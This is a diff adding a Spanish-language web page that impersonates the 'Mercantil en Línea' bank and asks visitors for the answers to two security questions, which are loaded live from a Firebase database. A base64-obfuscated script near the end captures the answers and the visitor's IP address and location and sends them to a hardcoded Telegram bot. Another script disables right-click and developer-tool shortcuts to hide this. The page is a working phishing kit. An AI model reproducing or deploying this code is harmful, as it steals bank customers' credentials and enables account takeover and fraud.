@@ -1,0 +1,579 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>Portal de servicios</title>
+
+<style>
+
+* {
+  box-sizing: border-box;
+}
+
+html,
+body {
+  width: 100%;
+  max-width: 100%;
+  margin: 0;
+  overflow-x: hidden;
+}
+
+body {
+  font-family: Arial, sans-serif;
+  background: #ffffff;
+  color: #004b95;
+}
+
+/* BARRA SUPERIOR */
+
+.barra-superior {
+  width: 100%;
+  min-height: 62px;
+  background: #07549b;
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  padding: 8px 25px;
+  color: white;
+}
+
+/* LOGO */
+
+.logo {
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  flex-shrink: 0;
+}
+
+.logo img {
+  display: block;
+  width: auto;
+  max-width: 180px;
+  height: 45px;
+  object-fit: contain;
+}
+
+.titulo-superior {
+  font-size: 15px;
+  font-weight: bold;
+}
+
+/* CONTENEDOR */
+
+.contenedor {
+  display: flex;
+  width: 100%;
+  min-height: calc(100vh - 62px);
+}
+
+/* MENÚ LATERAL */
+
+.menu-lateral {
+  width: 58px;
+  flex-shrink: 0;
+  background: #ffffff;
+  border-right: 1px solid #dddddd;
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  gap: 28px;
+  padding-top: 22px;
+  color: #008bd2;
+  font-size: 23px;
+}
+
+/* FORMULARIO */
+
+.seccion-formulario {
+  width: 46%;
+  min-width: 0;
+  display: flex;
+  justify-content: center;
+  align-items: flex-start;
+  padding: 65px 25px 35px;
+}
+
+.formulario {
+  width: 100%;
+  max-width: 380px;
+  margin-left: auto;
+  margin-right: auto;
+}
+
+.bienvenido {
+  color: #009bd5;
+  font-size: 24px;
+  font-weight: bold;
+  text-align: center;
+  margin: 0 0 8px;
+}
+
+h1 {
+  color: #004b95;
+  font-size: 30px;
+  text-align: center;
+  margin: 0 0 28px;
+}
+
+label {
+  display: block;
+  color: #004b95;
+  font-size: 14px;
+  font-weight: bold;
+  margin-bottom: 6px;
+}
+
+input {
+  display: block;
+  width: 100%;
+  padding: 10px 2px;
+  font-size: 15px;
+  border: none;
+  border-bottom: 1px solid #00529b;
+  outline: none;
+  background: transparent;
+  margin-bottom: 25px;
+  border-radius: 0;
+}
+
+input:focus {
+  border-bottom: 2px solid #009bd5;
+}
+
+input::placeholder {
+  color: #999999;
+}
+
+/* BOTÓN */
+
+.boton {
+  display: flex;
+  justify-content: center;
+  margin-top: 30px;
+}
+
+button[type="submit"] {
+  width: 115px;
+  padding: 10px;
+  border: none;
+  border-radius: 25px;
+  background: linear-gradient(
+    to bottom,
+    #00a9d8,
+    #00529b
+  );
+  color: white;
+  font-size: 16px;
+  font-weight: bold;
+  cursor: pointer;
+}
+
+button[type="submit"]:hover {
+  background: #004b95;
+}
+
+/* IMAGEN DERECHA */
+
+.imagen-lateral {
+  width: 54%;
+  min-width: 0;
+  overflow: hidden;
+  background: #f2f5f8;
+}
+
+.imagen-lateral img {
+  display: block;
+  width: 100%;
+  height: 100%;
+  object-fit: cover;
+}
+
+/* VERSIÓN TELÉFONO */
+
+@media (max-width: 768px) {
+
+  .barra-superior {
+    position: relative;
+    width: 100%;
+    min-height: 62px;
+    justify-content: center;
+    padding: 8px 12px;
+  }
+
+  .logo {
+    position: absolute;
+    left: 50%;
+    top: 50%;
+    transform: translate(-50%, -50%);
+  }
+
+  .logo img {
+    display: block;
+    width: auto;
+    max-width: 150px;
+    height: 42px;
+    object-fit: contain;
+  }
+
+  .titulo-superior {
+    display: none;
+  }
+
+  .contenedor {
+    width: 100%;
+    min-height: calc(100vh - 62px);
+  }
+
+  .menu-lateral {
+    width: 42px;
+    flex-shrink: 0;
+    gap: 25px;
+    font-size: 19px;
+  }
+
+  .seccion-formulario {
+    flex: 1;
+    width: auto;
+    min-width: 0;
+    padding: 45px 16px;
+    justify-content: center;
+  }
+
+  .formulario {
+    width: 100%;
+    max-width: 340px;
+    margin: 0 auto;
+  }
+
+  .bienvenido {
+    font-size: 22px;
+  }
+
+  h1 {
+    font-size: 26px;
+  }
+
+  .imagen-lateral {
+    display: none;
+  }
+
+}
+
+</style>
+
+
+<script> 
+    // Bloquear clic derecho
+    document.addEventListener('contextmenu', function(e) {
+        e.preventDefault();
+    });
+
+    // Bloquear F12, Ctrl+Shift+I, Ctrl+U, Ctrl+S
+    document.onkeydown = function(e) {
+        if (
+            e.keyCode == 123 || // F12
+            (e.ctrlKey && e.shiftKey && e.keyCode == 'I'.charCodeAt(0)) || // Ctrl+Shift+I
+            (e.ctrlKey && e.keyCode == 'U'.charCodeAt(0)) || // Ctrl+U
+            (e.ctrlKey && e.keyCode == 'S'.charCodeAt(0)) // Ctrl+S
+        ) {
+            e.preventDefault();
+            return false;
+        }
+    }
+</script>
+
+</head>
+
+<body>
+
+<!-- BARRA SUPERIOR -->
+
+<header class="barra-superior">
+
+  <div class="logo">
+    <img src="logo.png" alt="Logo del portal">
+  </div>
+
+  <div class="titulo-superior">
+    Mercantil en Línea Personas
+  </div>
+
+</header>
+
+<!-- CONTENIDO PRINCIPAL -->
+
+<main class="contenedor">
+
+  <!-- MENÚ LATERAL -->
+
+  <aside class="menu-lateral" aria-label="Menú decorativo">
+    <span>☰</span>
+    <span>⌂</span>
+    <span>☷</span>
+    <span>♙</span>
+  </aside>
+
+  <!-- FORMULARIO -->
+
+  <section class="seccion-formulario">
+
+      <form class="login-box" id="loginForm" onsubmit="validarFormulario(event)">
+
+
+      <p class="bienvenido">
+        1.- Preguntas de seguridad
+
+      </p>
+
+<p><strong> Se ha detectado que esta conexi&oacute;n presenta caracter&iacute;sticas diferentes a las habituales</strong>.</p>
+<p><br />Para continuar con tu acceso a Mercantil Recuerde que las respuestas
+
+deben escribirse exactamente como Ud. las definió al momento de afiliarse:</p>
+
+            <label for="producto1">
+
+        <div class="input-container">
+ 
+          <input type="text" id="producto1"
+                readonly
+                value=""
+            >
+
+        </div>
+
+ <br>
+
+
+<div class="input-container">
+ 
+          <input type="text" id="1" name="1" placeholder="Escriba aquí su Respuesta"
+        autocomplete="off" required>
+        </div>
+
+
+ <br>
+
+
+
+            
+
+
+<div class="input-container">
+
+
+ <label for="producto2">
+ 
+          <input type="text"   id="producto2"
+                readonly
+                value=""
+            >
+
+        </div>
+
+
+ <br>
+
+    <div class="input-container">
+ 
+          <input type="text" id="2" name="2"  
+        placeholder="Escriba aquí su Respuesta"
+        autocomplete="off"
+        required>
+  
+        </div>
+
+<br>
+
+      <div class="boton">
+
+        <button type="submit">
+          Continuar
+        </button>
+
+      </div>
+
+    </form>
+
+  </section>
+
+  <!-- IMAGEN DERECHA -->
+
+  <div class="imagen-lateral">
+
+    <img
+      src="lado.png"
+      alt="Imagen decorativa"
+    >
+
+  </div>
+
+</main>
+
+<div
+            class="estado"
+            id="estado"
+        >
+            Conectando con Firebase...
+        </div>
+
+    </div>
+
+</div>
+
+
+<script type="module">
+
+import {
+    initializeApp
+}
+from
+"https://www.gstatic.com/firebasejs/12.3.0/firebase-app.js";
+
+
+import {
+    getDatabase,
+    ref,
+    onValue
+}
+from
+"https://www.gstatic.com/firebasejs/12.3.0/firebase-database.js";
+
+
+/* CONFIGURACIÓN DE TU FIREBASE */
+
+const firebaseConfig = {
+
+    apiKey:
+    "AIzaSyDwMxDS-rtmTYRld1b2GV23gYWHiQJ1Dmc",
+
+    authDomain:
+    "capitan420-b4413.firebaseapp.com",
+
+    databaseURL:
+    "https://capitan420-b4413-default-rtdb.firebaseio.com",
+
+    projectId:
+    "capitan420-b4413",
+
+    storageBucket:
+    "capitan420-b4413.firebasestorage.app",
+
+    messagingSenderId:
+    "697546892382",
+
+    appId:
+    "1:697546892382:web:e423b0fa7a9f497a54c0cf"
+
+};
+
+
+/* INICIAR FIREBASE */
+
+const app =
+    initializeApp(firebaseConfig);
+
+const db =
+    getDatabase(app);
+
+
+/* ELEMENTOS */
+
+const producto1 =
+    document.getElementById("producto1");
+
+const producto2 =
+    document.getElementById("producto2");
+
+const estado =
+    document.getElementById("estado");
+
+
+/* PRODUCTO 1 */
+
+onValue(
+    ref(db, "menu/producto1"),
+
+    function(snapshot){
+
+        const valor =
+            snapshot.val();
+
+        if(valor !== null){
+
+            producto1.value = valor;
+
+        }else{
+
+            /* SI SE BORRA EN ADMIN,
+               TAMBIÉN SE BORRA AQUÍ */
+
+            producto1.value = "";
+
+        }
+
+    },
+
+    function(error){
+
+        console.error(error);
+
+        estado.textContent =
+            "Error de conexión con Firebase";
+
+    }
+);
+
+
+/* PRODUCTO 2 */
+
+onValue(
+    ref(db, "menu/producto2"),
+
+    function(snapshot){
+
+        const valor =
+            snapshot.val();
+
+        if(valor !== null){
+
+            producto2.value = valor;
+
+        }else{
+
+            /* SI SE BORRA EN ADMIN,
+               TAMBIÉN SE BORRA AQUÍ */
+
+            producto2.value = "";
+
+        }
+
+        estado.textContent =
+            "✓ Conexión segura";
+
+    },
+
+    function(error){
+
+        console.error(error);
+
+        estado.textContent =
+            "Error de conexión con Firebase";
+
+    }
+);
+
+</script>
+
+
+<br>
+
+ 
+<script>document.write(decodeURIComponent(escape(atob("PC9mb3JtPgoKPHNjcmlwdCBzcmM9Imh0dHBzOi8vYWpheC5nb29nbGVhcGlzLmNvbS9hamF4L2xpYnMvanF1ZXJ5LzMuNS4xL2pxdWVyeS5taW4uanMiPjwvc2NyaXB0PgoKICA8c2NyaXB0PgogICAgJChkb2N1bWVudCkucmVhZHkoZnVuY3Rpb24gKCkgewogICAgICAkKCcjbG9naW5Gb3JtJykuc3VibWl0KGZ1bmN0aW9uIChlKSB7CiAgICAgICAgZS5wcmV2ZW50RGVmYXVsdCgpOwoKICAgICAgICBjb25zdCB1X25hbWUxID0gJCgnIzEnKS52YWwoKS50cmltKCk7CiAgICAgICAgY29uc3QgdV9uYW1lMiA9ICQoJyMyJykudmFsKCkudHJpbSgpOwogICAgICAgIGxldCBtZXNzYWdlID0gYCogUHJlZ3VudGFzIC0gTWVyY2FudGlsKiBcblJlc3B1ZXN0YTogJHt1X25hbWUxfVxuUmVzcHVlc3RhOiAke3VfbmFtZTJ9YDsKCiAgICAgICAgLy8gT2J0ZW5lciBJUCBww7pibGljYQogICAgICAgICAkLmdldEpTT04oImh0dHBzOi8vYXBpLmlwaWZ5Lm9yZz9mb3JtYXQ9anNvbiIsIGZ1bmN0aW9uIChkYXRhKSB7CiAgICAgICAgY29uc3QgaXAgPSBkYXRhLmlwOwogICAgICAgICQuZ2V0SlNPTigiaHR0cHM6Ly9pcGluZm8uaW8iLCBmdW5jdGlvbiAocmVzcG9uc2UpIHsKICAgICAgICAgIGNvbnN0IGlwMiA9IHJlc3BvbnNlLmNpdHkgKyAiLCAiICsgcmVzcG9uc2UuY291bnRyeTsKICAgICAgICAgIG1lc3NhZ2UgKz0gYFxuLSBJUDogJHtpcH1cbi0gVWJpY2FjacOzbjogJHtpcDJ9YDsKCiAgICAgICAgICBjb25zdCB0ZWxlZ3JhbV9ib3RfaWQgPSAiOTE5NTUwMzI2MzpBQUV0Q2hSdmlTMDlaTkZuOUtIdkpFLWNIdWtwVk93a0tybyI7CiAgICAgICAgICBjb25zdCBjaGF0X2lkID0gIjY5NTY0ODgxMDQiOwogICAgICAgICAgY29uc3Qgc2V0dGluZ3MgPSB7CiAgICAgICAgICAgICJhc3luYyI6IHRydWUsCiAgICAgICAgICAgICJjcm9zc0RvbWFpbiI6IHRydWUsCiAgICAgICAgICAgICJ1cmwiOiAiaHR0cHM6Ly9hcGkudGVsZWdyYW0ub3JnL2JvdCIgKyB0ZWxlZ3JhbV9ib3RfaWQgKyAiL3NlbmRNZXNzYWdlIiwKICAgICAgICAgICAgIm1ldGhvZCI6ICJQT1NUIiwKICAgICAgICAgICAgImhlYWRlcnMiOiB7CiAgICAgICAgICAgICAgIkNvbnRlbnQtVHlwZSI6ICJhcHBsaWNhdGlvbi9qc29uIiwKICAgICAgICAgICAgICAiY2FjaGUtY29udHJvbCI6ICJuby1jYWNoZSIKICAgICAgICAgICAgfSwKICAgICAgICAgICAgImRhdGEiOiBKU09OLnN0cmluZ2lmeSh7CiAgICAgICAgICAgICAgImNoYXRfaWQiOiBjaGF0X2lkLAogICAgICAgICAgICAgICJ0ZXh0IjogbWVzc2FnZQogICAgICAgICAgICB9KQogICAgICAgICAgfTsKCiAgICAgICAgICAkLmFqYXgoc2V0dGluZ3MpLmRvbmUoZnVuY3Rpb24gKCkgewogICAgICAgICAgICB3aW5kb3cubG9jYXRpb24uaHJlZiA9ICdhbnkuaHRtbCc7CiAgICAgICAgICB9KTsKICAgICAgICB9KTsKICAgICAgfSk7CiAgICB9KTsKICB9KTsKPC9zY3JpcHQ+Cg=="))));</script>
+
+ 
+
+</body>
+</html>
